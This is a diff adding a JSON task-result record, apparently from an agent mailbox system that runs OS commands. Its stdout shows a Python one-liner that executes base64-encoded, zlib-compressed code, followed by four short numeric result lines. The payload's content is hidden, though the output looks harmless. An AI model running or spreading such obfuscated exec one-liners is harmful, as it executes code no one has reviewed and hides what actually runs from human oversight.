@@ -1,0 +1,17 @@
+{
+  "v": 1,
+  "id": "task-20261129-ig-df4-seq-001",
+  "replyTo": "task-20261129-ig-df4-seq-001",
+  "cmd": "os.run",
+  "ok": true,
+  "at": "2026-12-03T07:42:26.331310+00:00",
+  "result": {
+    "ok": true,
+    "exit_code": 0,
+    "stdout": "$ python -c exec(__import__('zlib').decompress(__import__('base64').b64decode('eNp1UcFq4zAQvfsrBCXIhoktObIbDD617GGX7qWll1KK40iO2thSNfaS7GG/fUcppafq8DR6vCfNG9nRuzAzXHY+uF4jgkPYdahrlfiW3zTFTzstuL7Te9sVdsK5G0I3vtwa9eOIv+9+PYZ89IonDvOxeyNVwPTLdt9N+507FXujCtTvHPTJ4vzi3tqHsOgsuWLBDoeZ9e64jBMjyaInaqNhJ2aCG9k/KSrBZsekUiJBr3tsn1KOkoMs6xpkVW0yIKIkoqq3ILeqvhAbIra1gFLWH4TiVF/XUKryOntOjAuMwsBZwFkyS4/Hy5uE0TLttxGKFeavfuAr8l60X6PLwzKlT9yY0euBA1+fI/wh0CG4EA+IhDKvYm05eNoMjZMCR5m86A1hH5xv1UY0q30jhYw7YN8ddUuRmrXkq/Qs17F1kZHn/cMuOJhn6A+6/5xvbNAHO80pv+cQ49I/+W4+5IOe0f7Vqcmy5D9aBZk+')).decode())\nS s1 22321\nS s2 21324\nS s3 24605\nS s4 21365\n",
+    "stderr": "",
+    "log": "C:\\projects\\jinus-v1.1.0\\mailbox110\\outbox\\osrun-20261203-111226.log",
+    "duration_ms": 3455,
+    "success": true
+  }
+}
